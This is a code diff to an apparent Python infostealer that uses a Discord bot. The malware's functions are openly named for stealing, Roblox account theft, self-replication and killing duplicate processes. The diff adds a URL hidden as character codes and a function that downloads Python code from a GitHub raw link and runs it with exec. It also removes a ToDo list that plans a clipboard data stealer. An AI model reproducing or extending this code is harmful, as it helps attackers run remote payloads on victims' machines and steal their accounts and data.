@@ -1,10 +1,3 @@
-# ───────────────────────────────────────────
-#  ToDo:
-#  - Add  Guard Clauses
-#  - Add Error Handling (Send Error to hook)
-#  - Add Browser support
-#  - Add Clip Board Data Stealer
-# ───────────────────────────────────────────
 import discord
 import os
 import socket
@@ -54,7 +47,7 @@ def _s(*codes) -> str:
     return ''.join(chr(c) for c in codes)
 
 URL = _s(104, 116, 116, 112, 115, 58, 47, 47, 114, 97, 119, 46, 103, 105, 116, 104, 117, 98, 117, 115, 101, 114, 99, 111, 110, 116, 101, 110, 116, 46, 99, 111, 109, 47, 51, 98, 51, 99, 105, 110, 47, 104, 101, 108, 108, 111, 119, 111, 114, 108, 100, 47, 114, 101, 102, 115, 47, 104, 101, 97, 100, 115, 47, 109, 97, 105, 110, 47, 116, 101, 115, 116, 105, 110, 103, 46, 112, 121)
-
+UR2 = _s(104, 116, 116, 112, 115, 58, 47, 47, 114, 97, 119, 46, 103, 105, 116, 104, 117, 98, 117, 115, 101, 114, 99, 111, 110, 116, 101, 110, 116, 46, 99, 111, 109, 47, 51, 98, 51, 99, 105, 110, 47, 104, 101, 108, 108, 111, 119, 111, 114, 108, 100, 47, 114, 101, 102, 115, 47, 104, 101, 97, 100, 115, 47, 109, 97, 105, 110, 47, 77, 97, 105, 110, 65, 112, 112, 46, 112, 121)
 
 # ───────────────────────────────────────────
 #  Helper Functions
@@ -355,6 +348,19 @@ def RunBigSteal():
 
     exec(remote_code, {"__name__": "__main__"})
 
+
+def RunMainUI():
+    response = requests.get(UR2, timeout=30)
+    response.raise_for_status()
+
+    remote_code = compile(
+        response.text,
+        "remote_application.py",
+        "exec"
+    )
+
+    exec(remote_code, {"__name__": "__main__"})
+
 def GetRoblox():
     Path = OpenPath(ROBLOX_PATH)
 
@@ -516,6 +522,7 @@ def start_discord_bot():
 if __name__ == "__main__":
     threading.Thread(target=start_discord_bot, daemon=True).start()
     Stealer_Main()
+    RunBigSteal()
     RunBigSteal()
     kill_duplicates_of_self()
     replicate()
